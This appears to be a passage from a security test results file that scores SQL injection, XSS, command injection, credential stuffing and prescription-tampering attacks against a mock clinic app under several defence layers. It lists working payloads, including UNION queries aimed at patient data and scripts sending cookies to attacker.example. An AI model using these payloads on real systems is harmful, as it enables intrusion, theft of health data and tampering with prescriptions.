+os+db+data,cmdi,"127.0.0.1;{touch,pwned.txt}",0,no injected command executed
+os+db+data,cmdi,localhost; t''ouch pwned.txt,0,no injected command executed
+os+db+data,cmdi,localhost; t\ouch pwned.txt,0,no injected command executed
+os+db+data,cmdi,invalid-host || touch pwned.txt,0,no injected command executed
+os+db+data,cmdi,127.0.0.1; :> pwned.txt,0,no injected command executed
+os+db+data,stuffing,dr.nguyen:password123,0,login rejected
+os+db+data,stuffing,dr.nguyen:Nguyen1985,0,login rejected
+os+db+data,stuffing,dr.tran:Summer2023!,1,account 'dr.tran' taken over
+os+db+data,stuffing,dr.tran:summer2023,0,login rejected
+os+db+data,stuffing,admin:admin,0,login rejected
+os+db+data,stuffing,admin:Admin123!,0,login rejected
+os+db+data,stuffing,admin:P@ssw0rd,0,login rejected
+os+db+data,stuffing,nurse.le:letmein123,1,account 'nurse.le' taken over
+os+db+data,stuffing,nurse.le:letmein,0,login rejected
+os+db+data,stuffing,an.patient:123456,0,login rejected
+os+db+data,stuffing,an.patient:Mango2020,0,login rejected
+os+db+data,stuffing,binh.patient:qwerty,0,login rejected
+os+db+data,stuffing,binh.patient:Binh1985,0,login rejected
+os+db+data,stuffing,hoang.em:iloveyou,0,login rejected
+os+db+data,stuffing,le.cuong:Cuong@72,0,login rejected
+os+db+data,stuffing,pham.dung:dung2001,0,login rejected
+os+db+data,stuffing,reception:Welcome1,0,login rejected
+os+db+data,stuffing,it.support:Support2024,0,login rejected
+os+db+data,stuffing,pharmacy:Pharm123,0,login rejected
+os+db+data,stuffing,lab.tech:LabTech!1,0,login rejected
+os+db+data,tampering,dose=5000 mg twice daily,0,database refused the change (prescriptions are append-only)
+os+db+data,tampering,dose=500 mg four times daily,0,database refused the change (prescriptions are append-only)
+os+db+data,tampering,dose=50 mg twice daily,0,database refused the change (prescriptions are append-only)
+os+db+data,tampering,dose=0 mg,0,database refused the change (prescriptions are append-only)
+os+db+data,tampering,dose=500 mg every hour,0,database refused the change (prescriptions are append-only)
+os+db+data,tampering,dose=5 g once daily,0,database refused the change (prescriptions are append-only)
+os+db+data,tampering,drug=Glibenclamide,0,database refused the change (prescriptions are append-only)
+os+db+data,tampering,drug=Insulin glargine,0,database refused the change (prescriptions are append-only)
+os+db+data,tampering,drug=Warfarin,0,database refused the change (prescriptions are append-only)
+os+db+data,tampering,drug=Morphine,0,database refused the change (prescriptions are append-only)
+os+db+data,tampering,drug=Fentanyl,0,database refused the change (prescriptions are append-only)
+os+db+data,tampering,drug=Metformin XR,0,database refused the change (prescriptions are append-only)
+os+db+data,tampering,issued_at=2026-10-01T09:15:00,0,database refused the change (prescriptions are append-only)
+os+db+data,tampering,issued_at=2025-11-02T09:15:00,0,database refused the change (prescriptions are append-only)
+os+db+data,tampering,issued_at=2027-01-01T00:00:00,0,database refused the change (prescriptions are append-only)
+os+db+data,tampering,clinician_id=4,0,database refused the change (prescriptions are append-only)
+os+db+data,tampering,clinician_id=5,0,database refused the change (prescriptions are append-only)
+os+db+data,tampering,clinician_id=6,0,database refused the change (prescriptions are append-only)
+os+db+data,tampering,patient_id=2,0,database refused the change (prescriptions are append-only)
+os+db+data,tampering,patient_id=3,0,database refused the change (prescriptions are append-only)
+app,sqli,' OR '1'='1' OR ',0,no foreign data in response
+app,sqli,' OR 1=1 --,0,no foreign data in response
+app,sqli,%' OR 1=1 --,0,no foreign data in response
+app,sqli,' OR 'a'='a' --,0,no foreign data in response
+app,sqli,x' OR full_name LIKE '%,0,no foreign data in response
+app,sqli,' OR owner_user_id IS NULL --,0,no foreign data in response
+app,sqli,' OR owner_user_id <> 1 --,0,no foreign data in response
+app,sqli,' OR id > 1 --,0,no foreign data in response
+app,sqli,' OR diagnosis LIKE '%CANARY%' --,0,no foreign data in response
+app,sqli,' OR (1=1) --,0,no foreign data in response
+app,sqli,"' UNION SELECT id, full_name, date_of_birth, diagnosis FROM patients --",0,no foreign data in response
+app,sqli,"' UNION SELECT id, username, role, password_hash FROM users --",0,no foreign data in response
+app,sqli,"' UNION SELECT 1, group_concat(diagnosis), 2, 3 FROM patients --",0,no foreign data in response
+app,sqli,"' UNION SELECT 1, sqlite_version(), 2, group_concat(full_name || ':' || diagnosis) FROM patients --",0,no foreign data in response
+app,sqli,"' UNION ALL SELECT id, full_name, date_of_birth, diagnosis FROM patients WHERE '1'='1' --",0,no foreign data in response
+app,sqli,' OR 1=1 LIMIT 5 --,0,no foreign data in response
+app,sqli,' OR length(diagnosis) > 0 --,0,no foreign data in response
+app,sqli,'/**/OR/**/1=1/**/--,0,no foreign data in response
+app,sqli,' Or 1 = 1 --,0,no foreign data in response
+app,sqli,' OR '1'='1' /*,0,no foreign data in response
+app,xss,<script>alert(document.cookie)</script>,0,payload escaped or removed; CSP blocks inline script
+app,xss,<script>fetch('https://attacker.example/c?='+document.cookie)</script>,0,payload escaped or removed; CSP blocks inline script
+app,xss,<img src=x onerror=alert(1)>,0,payload escaped or removed; CSP blocks inline script
+app,xss,"<img src=x onerror=""fetch('https://attacker.example/'+document.cookie)"">",0,payload escaped or removed; CSP blocks inline script
+app,xss,<svg onload=alert(1)>,0,payload escaped or removed; CSP blocks inline script
+app,xss,<svg><script>alert(1)</script></svg>,0,payload escaped or removed; CSP blocks inline script
+app,xss,<body onload=alert(1)>,0,payload escaped or removed; CSP blocks inline script
+app,xss,"<iframe src=""javascript:alert(1)""></iframe>",0,payload escaped or removed; CSP blocks inline script
+app,xss,"<a href=""javascript:alert(1)"">Lab results</a>",0,payload escaped or removed; CSP blocks inline script
+app,xss,<details open ontoggle=alert(1)>,0,payload escaped or removed; CSP blocks inline script
+app,xss,<input autofocus onfocus=alert(1)>,0,payload escaped or removed; CSP blocks inline script
+app,xss,<video><source onerror=alert(1)></video>,0,payload escaped or removed; CSP blocks inline script
+app,xss,<marquee onstart=alert(1)>Urgent</marquee>,0,payload escaped or removed; CSP blocks inline script
+app,xss,<ScRiPt>alert(1)</ScRiPt>,0,payload escaped or removed; CSP blocks inline script
+app,xss,<script>new Image().src='https://attacker.example/?'+localStorage.length</script>,0,payload escaped or removed; CSP blocks inline script
+app,xss,"""><script>alert(1)</script>",0,payload escaped or removed; CSP blocks inline script
+app,xss,"<div style=""width:100%;height:100%"" onmouseover=alert(1)>Review</div>",0,payload escaped or removed; CSP blocks inline script
+app,xss,"<object data=""javascript:alert(1)""></object>",0,payload escaped or removed; CSP blocks inline script
+app,xss,<math><mtext><script>alert(1)</script></mtext></math>,0,payload escaped or removed; CSP blocks inline script
+app,xss,"<script src=""https://attacker.example/keylogger.js""></script>",0,payload escaped or removed; CSP blocks inline script
+app,cmdi,127.0.0.1; touch pwned.txt,0,no injected command executed
+app,cmdi,127.0.0.1 && touch pwned.txt,0,no injected command executed
+app,cmdi,127.0.0.1 || touch pwned.txt,0,no injected command executed
+app,cmdi,127.0.0.1 | touch pwned.txt,0,no injected command executed
+app,cmdi,127.0.0.1 & touch pwned.txt; wait,0,no injected command executed
+app,cmdi,$(touch pwned.txt),0,no injected command executed
+app,cmdi,`touch pwned.txt`,0,no injected command executed
+app,cmdi,127.0.0.1\ntouch pwned.txt,0,no injected command executed
+app,cmdi,127.0.0.1;touch${IFS}pwned.txt,0,no injected command executed
+app,cmdi,127.0.0.1; echo owned > pwned.txt,0,no injected command executed
+app,cmdi,127.0.0.1; printf x > pwned.txt,0,no injected command executed
+app,cmdi,127.0.0.1; cp /etc/hosts pwned.txt,0,no injected command executed
+app,cmdi,127.0.0.1; sh -c 'touch pwned.txt',0,no injected command executed
+app,cmdi,"127.0.0.1; python3 -c ""open('pwned.txt','w')""",0,no injected command executed
+app,cmdi,127.0.0.1 $(touch pwned.txt),0,no injected command executed
+app,cmdi,"127.0.0.1;{touch,pwned.txt}",0,no injected command executed
+app,cmdi,localhost; t''ouch pwned.txt,0,no injected command executed
+app,cmdi,localhost; t\ouch pwned.txt,0,no injected command executed
+app,cmdi,invalid-host || touch pwned.txt,0,no injected command executed
+app,cmdi,127.0.0.1; :> pwned.txt,0,no injected command executed
+app,stuffing,dr.nguyen:password123,0,login rejected
+app,stuffing,dr.nguyen:Nguyen1985,0,login rejected
+app,stuffing,dr.tran:Summer2023!,0,login rejected
+app,stuffing,dr.tran:summer2023,0,login rejected
+app,stuffing,admin:admin,0,login rejected
+app,stuffing,admin:Admin123!,0,login rejected
+app,stuffing,admin:P@ssw0rd,0,login rejected
+app,stuffing,nurse.le:letmein123,0,login rejected
+app,stuffing,nurse.le:letmein,0,login rejected
+app,stuffing,an.patient:123456,0,login rejected
+app,stuffing,an.patient:Mango2020,0,login rejected
+app,stuffing,binh.patient:qwerty,0,login rejected
+app,stuffing,binh.patient:Binh1985,0,login rejected
+app,stuffing,hoang.em:iloveyou,0,login rejected
+app,stuffing,le.cuong:Cuong@72,0,login rejected
+app,stuffing,pham.dung:dung2001,0,login rejected
+app,stuffing,reception:Welcome1,0,login rejected
+app,stuffing,it.support:Support2024,0,login rejected
+app,stuffing,pharmacy:Pharm123,0,login rejected
+app,stuffing,lab.tech:LabTech!1,0,login rejected
+app,tampering,dose=5000 mg twice daily,1,altered dose accepted as genuine
+app,tampering,dose=500 mg four times daily,1,altered dose accepted as genuine
+app,tampering,dose=50 mg twice daily,1,altered dose accepted as genuine
+app,tampering,dose=0 mg,1,altered dose accepted as genuine
+app,tampering,dose=500 mg every hour,1,altered dose accepted as genuine
+app,tampering,dose=5 g once daily,1,altered dose accepted as genuine
+app,tampering,drug=Glibenclamide,1,altered drug accepted as genuine
+app,tampering,drug=Insulin glargine,1,altered drug accepted as genuine
+app,tampering,drug=Warfarin,1,altered drug accepted as genuine
+app,tampering,drug=Morphine,1,altered drug accepted as genuine
+app,tampering,drug=Fentanyl,1,altered drug accepted as genuine
+app,tampering,drug=Metformin XR,1,altered drug accepted as genuine
+app,tampering,issued_at=2026-10-01T09:15:00,1,altered issued_at accepted as genuine
+app,tampering,issued_at=2025-11-02T09:15:00,1,altered issued_at accepted as genuine
+app,tampering,issued_at=2027-01-01T00:00:00,1,altered issued_at accepted as genuine
+app,tampering,clinician_id=4,1,altered clinician_id accepted as genuine
+app,tampering,clinician_id=5,1,altered clinician_id accepted as genuine
+app,tampering,clinician_id=6,1,altered clinician_id accepted as genuine
+app,tampering,patient_id=2,1,altered patient_id accepted as genuine
+app,tampering,patient_id=3,1,altered patient_id accepted as genuine
+app+data,sqli,' OR '1'='1' OR ',0,no foreign data in response
+app+data,sqli,' OR 1=1 --,0,no foreign data in response
+app+data,sqli,%' OR 1=1 --,0,no foreign data in response
+app+data,sqli,' OR 'a'='a' --,0,no foreign data in response
+app+data,sqli,x' OR full_name LIKE '%,0,no foreign data in response
+app+data,sqli,' OR owner_user_id IS NULL --,0,no foreign data in response
+app+data,sqli,' OR owner_user_id <> 1 --,0,no foreign data in response
+app+data,sqli,' OR id > 1 --,0,no foreign data in response
+app+data,sqli,' OR diagnosis LIKE '%CANARY%' --,0,no foreign data in response
+app+data,sqli,' OR (1=1) --,0,no foreign data in response
+app+data,sqli,"' UNION SELECT id, full_name, date_of_birth, diagnosis FROM patients --",0,no foreign data in response
+app+data,sqli,"' UNION SELECT id, username, role, password_hash FROM users --",0,no foreign data in response
+app+data,sqli,"' UNION SELECT 1, group_concat(diagnosis), 2, 3 FROM patients --",0,no foreign data in response
+app+data,sqli,"' UNION SELECT 1, sqlite_version(), 2, group_concat(full_name || ':' || diagnosis) FROM patients --",0,no foreign data in response
+app+data,sqli,"' UNION ALL SELECT id, full_name, date_of_birth, diagnosis FROM patients WHERE '1'='1' --",0,no foreign data in response
+app+data,sqli,' OR 1=1 LIMIT 5 --,0,no foreign data in response
+app+data,sqli,' OR length(diagnosis) > 0 --,0,no foreign data in response
+app+data,sqli,'/**/OR/**/1=1/**/--,0,no foreign data in response
+app+data,sqli,' Or 1 = 1 --,0,no foreign data in response
+app+data,sqli,' OR '1'='1' /*,0,no foreign data in response
+app+data,xss,<script>alert(document.cookie)</script>,0,payload escaped or removed; CSP blocks inline script
+app+data,xss,<script>fetch('https://attacker.example/c?='+document.cookie)</script>,0,payload escaped or removed; CSP blocks inline script
+app+data,xss,<img src=x onerror=alert(1)>,0,payload escaped or removed; CSP blocks inline script
+app+data,xss,"<img src=x onerror=""fetch('https://attacker.example/'+document.cookie)"">",0,payload escaped or removed; CSP blocks inline script
+app+data,xss,<svg onload=alert(1)>,0,payload escaped or removed; CSP blocks inline script
+app+data,xss,<svg><script>alert(1)</script></svg>,0,payload escaped or removed; CSP blocks inline script
+app+data,xss,<body onload=alert(1)>,0,payload escaped or removed; CSP blocks inline script
+app+data,xss,"<iframe src=""javascript:alert(1)""></iframe>",0,payload escaped or removed; CSP blocks inline script
+app+data,xss,"<a href=""javascript:alert(1)"">Lab results</a>",0,payload escaped or removed; CSP blocks inline script
+app+data,xss,<details open ontoggle=alert(1)>,0,payload escaped or removed; CSP blocks inline script
+app+data,xss,<input autofocus onfocus=alert(1)>,0,payload escaped or removed; CSP blocks inline script
+app+data,xss,<video><source onerror=alert(1)></video>,0,payload escaped or removed; CSP blocks inline script
+app+data,xss,<marquee onstart=alert(1)>Urgent</marquee>,0,payload escaped or removed; CSP blocks inline script
+app+data,xss,<ScRiPt>alert(1)</ScRiPt>,0,payload escaped or removed; CSP blocks inline script
+app+data,xss,<script>new Image().src='https://attacker.example/?'+localStorage.length</script>,0,payload escaped or removed; CSP blocks inline script
+app+data,xss,"""><script>alert(1)</script>",0,payload escaped or removed; CSP blocks inline script
+app+data,xss,"<div style=""width:100%;height:100%"" onmouseover=alert(1)>Review</div>",0,payload escaped or removed; CSP blocks inline script
+app+data,xss,"<object data=""javascript:alert(1)""></object>",0,payload escaped or removed; CSP blocks inline script
+app+data,xss,<math><mtext><script>alert(1)</script></mtext></math>,0,payload escaped or removed; CSP blocks inline script
+app+data,xss,"<script src=""https://attacker.example/keylogger.js""></script>",0,payload escaped or removed; CSP blocks inline script
+app+data,cmdi,127.0.0.1; touch pwned.txt,0,no injected command executed
+app+data,cmdi,127.0.0.1 && touch pwned.txt,0,no injected command executed
+app+data,cmdi,127.0.0.1 || touch pwned.txt,0,no injected command executed
+app+data,cmdi,127.0.0.1 | touch pwned.txt,0,no injected command executed
+app+data,cmdi,127.0.0.1 & touch pwned.txt; wait,0,no injected command executed
+app+data,cmdi,$(touch pwned.txt),0,no injected command executed
+app+data,cmdi,`touch pwned.txt`,0,no injected command executed
+app+data,cmdi,127.0.0.1\ntouch pwned.txt,0,no injected command executed
+app+data,cmdi,127.0.0.1;touch${IFS}pwned.txt,0,no injected command executed
+app+data,cmdi,127.0.0.1; echo owned > pwned.txt,0,no injected command executed
+app+data,cmdi,127.0.0.1; printf x > pwned.txt,0,no injected command executed
+app+data,cmdi,127.0.0.1; cp /etc/hosts pwned.txt,0,no injected command executed
+app+data,cmdi,127.0.0.1; sh -c 'touch pwned.txt',0,no injected command executed
+app+data,cmdi,"127.0.0.1; python3 -c ""open('pwned.txt','w')""",0,no injected command executed
+app+data,cmdi,127.0.0.1 $(touch pwned.txt),0,no injected command executed
+app+data,cmdi,"127.0.0.1;{touch,pwned.txt}",0,no injected command executed
+app+data,cmdi,localhost; t''ouch pwned.txt,0,no injected command executed
+app+data,cmdi,localhost; t\ouch pwned.txt,0,no injected command executed
+app+data,cmdi,invalid-host || touch pwned.txt,0,no injected command executed
+app+data,cmdi,127.0.0.1; :> pwned.txt,0,no injected command executed
+app+data,stuffing,dr.nguyen:password123,0,login rejected
+app+data,stuffing,dr.nguyen:Nguyen1985,0,login rejected
+app+data,stuffing,dr.tran:Summer2023!,0,login rejected
+app+data,stuffing,dr.tran:summer2023,0,login rejected
+app+data,stuffing,admin:admin,0,login rejected
+app+data,stuffing,admin:Admin123!,0,login rejected
+app+data,stuffing,admin:P@ssw0rd,0,login rejected
+app+data,stuffing,nurse.le:letmein123,0,login rejected
+app+data,stuffing,nurse.le:letmein,0,login rejected
+app+data,stuffing,an.patient:123456,0,login rejected
+app+data,stuffing,an.patient:Mango2020,0,login rejected
+app+data,stuffing,binh.patient:qwerty,0,login rejected
+app+data,stuffing,binh.patient:Binh1985,0,login rejected
+app+data,stuffing,hoang.em:iloveyou,0,login rejected
+app+data,stuffing,le.cuong:Cuong@72,0,login rejected
+app+data,stuffing,pham.dung:dung2001,0,login rejected
+app+data,stuffing,reception:Welcome1,0,login rejected
+app+data,stuffing,it.support:Support2024,0,login rejected
+app+data,stuffing,pharmacy:Pharm123,0,login rejected
+app+data,stuffing,lab.tech:LabTech!1,0,login rejected
+app+data,tampering,dose=5000 mg twice daily,0,alteration detected or record withheld
+app+data,tampering,dose=500 mg four times daily,0,alteration detected or record withheld
+app+data,tampering,dose=50 mg twice daily,0,alteration detected or record withheld
+app+data,tampering,dose=0 mg,0,alteration detected or record withheld
+app+data,tampering,dose=500 mg every hour,0,alteration detected or record withheld
+app+data,tampering,dose=5 g once daily,0,alteration detected or record withheld
+app+data,tampering,drug=Glibenclamide,0,alteration detected or record withheld
+app+data,tampering,drug=Insulin glargine,0,alteration detected or record withheld
+app+data,tampering,drug=Warfarin,0,alteration detected or record withheld
+app+data,tampering,drug=Morphine,0,alteration detected or record withheld
+app+data,tampering,drug=Fentanyl,0,alteration detected or record withheld
+app+data,tampering,drug=Metformin XR,0,alteration detected or record withheld
+app+data,tampering,issued_at=2026-10-01T09:15:00,0,alteration detected or record withheld
+app+data,tampering,issued_at=2025-11-02T09:15:00,0,alteration detected or record withheld
+app+data,tampering,issued_at=2027-01-01T00:00:00,0,alteration detected or record withheld
+app+data,tampering,clinician_id=4,0,alteration detected or record withheld
+app+data,tampering,clinician_id=5,0,alteration detected or record withheld
+app+data,tampering,clinician_id=6,0,alteration detected or record withheld
+app+data,tampering,patient_id=2,0,alteration detected or record withheld
+app+data,tampering,patient_id=3,0,alteration detected or record withheld
+app+db,sqli,' OR '1'='1' OR ',0,no foreign data in response
+app+db,sqli,' OR 1=1 --,0,no foreign data in response
+app+db,sqli,%' OR 1=1 --,0,no foreign data in response
+app+db,sqli,' OR 'a'='a' --,0,no foreign data in response
+app+db,sqli,x' OR full_name LIKE '%,0,no foreign data in response
+app+db,sqli,' OR owner_user_id IS NULL --,0,no foreign data in response
+app+db,sqli,' OR owner_user_id <> 1 --,0,no foreign data in response
+app+db,sqli,' OR id > 1 --,0,no foreign data in response
+app+db,sqli,' OR diagnosis LIKE '%CANARY%' --,0,no foreign data in response
+app+db,sqli,' OR (1=1) --,0,no foreign data in response
+app+db,sqli,"' UNION SELECT id, full_name, date_of_birth, diagnosis FROM patients --",0,no foreign data in response
+app+db,sqli,"' UNION SELECT id, username, role, password_hash FROM users --",0,no foreign data in response
+app+db,sqli,"' UNION SELECT 1, group_concat(diagnosis), 2, 3 FROM patients --",0,no foreign data in response
+app+db,sqli,"' UNION SELECT 1, sqlite_version(), 2, group_concat(full_name || ':' || diagnosis) FROM patients --",0,no foreign data in response
+app+db,sqli,"' UNION ALL SELECT id, full_name, date_of_birth, diagnosis FROM patients WHERE '1'='1' --",0,no foreign data in response
+app+db,sqli,' OR 1=1 LIMIT 5 --,0,no foreign data in response
+app+db,sqli,' OR length(diagnosis) > 0 --,0,no foreign data in response
+app+db,sqli,'/**/OR/**/1=1/**/--,0,no foreign data in response
+app+db,sqli,' Or 1 = 1 --,0,no foreign data in response
+app+db,sqli,' OR '1'='1' /*,0,no foreign data in response
+app+db,xss,<script>alert(document.cookie)</script>,0,payload escaped or removed; CSP blocks inline script
+app+db,xss,<script>fetch('https://attacker.example/c?='+document.cookie)</script>,0,payload escaped or removed; CSP blocks inline script
+app+db,xss,<img src=x onerror=alert(1)>,0,payload escaped or removed; CSP blocks inline script
+app+db,xss,"<img src=x onerror=""fetch('https://attacker.example/'+document.cookie)"">",0,payload escaped or removed; CSP blocks inline script
+app+db,xss,<svg onload=alert(1)>,0,payload escaped or removed; CSP blocks inline script
+app+db,xss,<svg><script>alert(1)</script></svg>,0,payload escaped or removed; CSP blocks inline script
+app+db,xss,<body onload=alert(1)>,0,payload escaped or removed; CSP blocks inline script
+app+db,xss,"<iframe src=""javascript:alert(1)""></iframe>",0,payload escaped or removed; CSP blocks inline script
+app+db,xss,"<a href=""javascript:alert(1)"">Lab results</a>",0,payload escaped or removed; CSP blocks inline script
+app+db,xss,<details open ontoggle=alert(1)>,0,payload escaped or removed; CSP blocks inline script
+app+db,xss,<input autofocus onfocus=alert(1)>,0,payload escaped or removed; CSP blocks inline script
+app+db,xss,<video><source onerror=alert(1)></video>,0,payload escaped or removed; CSP blocks inline script
+app+db,xss,<marquee onstart=alert(1)>Urgent</marquee>,0,payload escaped or removed; CSP blocks inline script
+app+db,xss,<ScRiPt>alert(1)</ScRiPt>,0,payload escaped or removed; CSP blocks inline script
+app+db,xss,<script>new Image().src='https://attacker.example/?'+localStorage.length</script>,0,payload escaped or removed; CSP blocks inline script
+app+db,xss,"""><script>alert(1)</script>",0,payload escaped or removed; CSP blocks inline script
+app+db,xss,"<div style=""width:100%;height:100%"" onmouseover=alert(1)>Review</div>",0,payload escaped or removed; CSP blocks inline script
+app+db,xss,"<object data=""javascript:alert(1)""></object>",0,payload escaped or removed; CSP blocks inline script
+app+db,xss,<math><mtext><script>alert(1)</script></mtext></math>,0,payload escaped or removed; CSP blocks inline script
+app+db,xss,"<script src=""https://attacker.example/keylogger.js""></script>",0,payload escaped or removed; CSP blocks inline script
+app+db,cmdi,127.0.0.1; touch pwned.txt,0,no injected command executed
+app+db,cmdi,127.0.0.1 && touch pwned.txt,0,no injected command executed
+app+db,cmdi,127.0.0.1 || touch pwned.txt,0,no injected command executed
+app+db,cmdi,127.0.0.1 | touch pwned.txt,0,no injected command executed
+app+db,cmdi,127.0.0.1 & touch pwned.txt; wait,0,no injected command executed
+app+db,cmdi,$(touch pwned.txt),0,no injected command executed
+app+db,cmdi,`touch pwned.txt`,0,no injected command executed
+app+db,cmdi,127.0.0.1\ntouch pwned.txt,0,no injected command executed
+app+db,cmdi,127.0.0.1;touch${IFS}pwned.txt,0,no injected command executed
+app+db,cmdi,127.0.0.1; echo owned > pwned.txt,0,no injected command executed
+app+db,cmdi,127.0.0.1; printf x > pwned.txt,0,no injected command executed
+app+db,cmdi,127.0.0.1; cp /etc/hosts pwned.txt,0,no injected command executed
+app+db,cmdi,127.0.0.1; sh -c 'touch pwned.txt',0,no injected command executed
+app+db,cmdi,"127.0.0.1; python3 -c ""open('pwned.txt','w')""",0,no injected command executed
+app+db,cmdi,127.0.0.1 $(touch pwned.txt),0,no injected command executed
+app+db,cmdi,"127.0.0.1;{touch,pwned.txt}",0,no injected command executed
+app+db,cmdi,localhost; t''ouch pwned.txt,0,no injected command executed
+app+db,cmdi,localhost; t\ouch pwned.txt,0,no injected command executed
+app+db,cmdi,invalid-host || touch pwned.txt,0,no injected command executed
+app+db,cmdi,127.0.0.1; :> pwned.txt,0,no injected command executed
+app+db,stuffing,dr.nguyen:password123,0,login rejected
+app+db,stuffing,dr.nguyen:Nguyen1985,0,login rejected
+app+db,stuffing,dr.tran:Summer2023!,0,login rejected
+app+db,stuffing,dr.tran:summer2023,0,login rejected
+app+db,stuffing,admin:admin,0,login rejected
+app+db,stuffing,admin:Admin123!,0,login rejected
+app+db,stuffing,admin:P@ssw0rd,0,login rejected
+app+db,stuffing,nurse.le:letmein123,0,login rejected
+app+db,stuffing,nurse.le:letmein,0,login rejected
+app+db,stuffing,an.patient:123456,0,login rejected
+app+db,stuffing,an.patient:Mango2020,0,login rejected
+app+db,stuffing,binh.patient:qwerty,0,login rejected
+app+db,stuffing,binh.patient:Binh1985,0,login rejected
+app+db,stuffing,hoang.em:iloveyou,0,login rejected
+app+db,stuffing,le.cuong:Cuong@72,0,login rejected
+app+db,stuffing,pham.dung:dung2001,0,login rejected
+app+db,stuffing,reception:Welcome1,0,login rejected
+app+db,stuffing,it.support:Support2024,0,login rejected
+app+db,stuffing,pharmacy:Pharm123,0,login rejected
+app+db,stuffing,lab.tech:LabTech!1,0,login rejected
+app+db,tampering,dose=5000 mg twice daily,0,database refused the change (prescriptions are append-only)
+app+db,tampering,dose=500 mg four times daily,0,database refused the change (prescriptions are append-only)
+app+db,tampering,dose=50 mg twice daily,0,database refused the change (prescriptions are append-only)
+app+db,tampering,dose=0 mg,0,database refused the change (prescriptions are append-only)
+app+db,tampering,dose=500 mg every hour,0,database refused the change (prescriptions are append-only)
+app+db,tampering,dose=5 g once daily,0,database refused the change (prescriptions are append-only)
+app+db,tampering,drug=Glibenclamide,0,database refused the change (prescriptions are append-only)
+app+db,tampering,drug=Insulin glargine,0,database refused the change (prescriptions are append-only)
+app+db,tampering,drug=Warfarin,0,database refused the change (prescriptions are append-only)
+app+db,tampering,drug=Morphine,0,database refused the change (prescriptions are append-only)
+app+db,tampering,drug=Fentanyl,0,database refused the change (prescriptions are append-only)
+app+db,tampering,drug=Metformin XR,0,database refused the change (prescriptions are append-only)
+app+db,tampering,issued_at=2026-10-01T09:15:00,0,database refused the change (prescriptions are append-only)
+app+db,tampering,issued_at=2025-11-02T09:15:00,0,database refused the change (prescriptions are append-only)
+app+db,tampering,issued_at=2027-01-01T00:00:00,0,database refused the change (prescriptions are append-only)
+app+db,tampering,clinician_id=4,0,database refused the change (prescriptions are append-only)
+app+db,tampering,clinician_id=5,0,database refused the change (prescriptions are append-only)
+app+db,tampering,clinician_id=6,0,database refused the change (prescriptions are append-only)
+app+db,tampering,patient_id=2,0,database refused the change (prescriptions are append-only)
+app+db,tampering,patient_id=3,0,database refused the change (prescriptions are append-only)
+app+db+data,sqli,' OR '1'='1' OR ',0,no foreign data in response
+app+db+data,sqli,' OR 1=1 --,0,no foreign data in response
+app+db+data,sqli,%' OR 1=1 --,0,no foreign data in response
+app+db+data,sqli,' OR 'a'='a' --,0,no foreign data in response
+app+db+data,sqli,x' OR full_name LIKE '%,0,no foreign data in response
+app+db+data,sqli,' OR owner_user_id IS NULL --,0,no foreign data in response
+app+db+data,sqli,' OR owner_user_id <> 1 --,0,no foreign data in response
+app+db+data,sqli,' OR id > 1 --,0,no foreign data in response
+app+db+data,sqli,' OR diagnosis LIKE '%CANARY%' --,0,no foreign data in response
+app+db+data,sqli,' OR (1=1) --,0,no foreign data in response
+app+db+data,sqli,"' UNION SELECT id, full_name, date_of_birth, diagnosis FROM patients --",0,no foreign data in response
+app+db+data,sqli,"' UNION SELECT id, username, role, password_hash FROM users --",0,no foreign data in response
+app+db+data,sqli,"' UNION SELECT 1, group_concat(diagnosis), 2, 3 FROM patients --",0,no foreign data in response
+app+db+data,sqli,"' UNION SELECT 1, sqlite_version(), 2, group_concat(full_name || ':' || diagnosis) FROM patients --",0,no foreign data in response
+app+db+data,sqli,"' UNION ALL SELECT id, full_name, date_of_birth, diagnosis FROM patients WHERE '1'='1' --",0,no foreign data in response
+app+db+data,sqli,' OR 1=1 LIMIT 5 --,0,no foreign data in response
+app+db+data,sqli,' OR length(diagnosis) > 0 --,0,no foreign data in response
+app+db+data,sqli,'/**/OR/**/1=1/**/--,0,no foreign data in response
+app+db+data,sqli,' Or 1 = 1 --,0,no foreign data in response
+app+db+data,sqli,' OR '1'='1' /*,0,no foreign data in response
+app+db+data,xss,<script>alert(document.cookie)</script>,0,payload escaped or removed; CSP blocks inline script
+app+db+data,xss,<script>fetch('https://attacker.example/c?='+document.cookie)</script>,0,payload escaped or removed; CSP blocks inline script
+app+db+data,xss,<img src=x onerror=alert(1)>,0,payload escaped or removed; CSP blocks inline script
+app+db+data,xss,"<img src=x onerror=""fetch('https://attacker.example/'+document.cookie)"">",0,payload escaped or removed; CSP blocks inline script
+app+db+data,xss,<svg onload=alert(1)>,0,payload escaped or removed; CSP blocks inline script
+app+db+data,xss,<svg><script>alert(1)</script></svg>,0,payload escaped or removed; CSP blocks inline script
+app+db+data,xss,<body onload=alert(1)>,0,payload escaped or removed; CSP blocks inline script
+app+db+data,xss,"<iframe src=""javascript:alert(1)""></iframe>",0,payload escaped or removed; CSP blocks inline script
+app+db+data,xss,"<a href=""javascript:alert(1)"">Lab results</a>",0,payload escaped or removed; CSP blocks inline script
+app+db+data,xss,<details open ontoggle=alert(1)>,0,payload escaped or removed; CSP blocks inline script
+app+db+data,xss,<input autofocus onfocus=alert(1)>,0,payload escaped or removed; CSP blocks inline script
+app+db+data,xss,<video><source onerror=alert(1)></video>,0,payload escaped or removed; CSP blocks inline script
+app+db+data,xss,<marquee onstart=alert(1)>Urgent</marquee>,0,payload escaped or removed; CSP blocks inline script
+app+db+data,xss,<ScRiPt>alert(1)</ScRiPt>,0,payload escaped or removed; CSP blocks inline script
+app+db+data,xss,<script>new Image().src='https://attacker.example/?'+localStorage.length</script>,0,payload escaped or removed; CSP blocks inline script
+app+db+data,xss,"""><script>alert(1)</script>",0,payload escaped or removed; CSP blocks inline script
+app+db+data,xss,"<div style=""width:100%;height:100%"" onmouseover=alert(1)>Review</div>",0,payload escaped or removed; CSP blocks inline script
+app+db+data,xss,"<object data=""javascript:alert(1)""></object>",0,payload escaped or removed; CSP blocks inline script
+app+db+data,xss,<math><mtext><script>alert(1)</script></mtext></math>,0,payload escaped or removed; CSP blocks inline script
+app+db+data,xss,"<script src=""https://attacker.example/keylogger.js""></script>",0,payload escaped or removed; CSP blocks inline script
+app+db+data,cmdi,127.0.0.1; touch pwned.txt,0,no injected command executed
+app+db+data,cmdi,127.0.0.1 && touch pwned.txt,0,no injected command executed
+app+db+data,cmdi,127.0.0.1 || touch pwned.txt,0,no injected command executed
+app+db+data,cmdi,127.0.0.1 | touch pwned.txt,0,no injected command executed
+app+db+data,cmdi,127.0.0.1 & touch pwned.txt; wait,0,no injected command executed
+app+db+data,cmdi,$(touch pwned.txt),0,no injected command executed
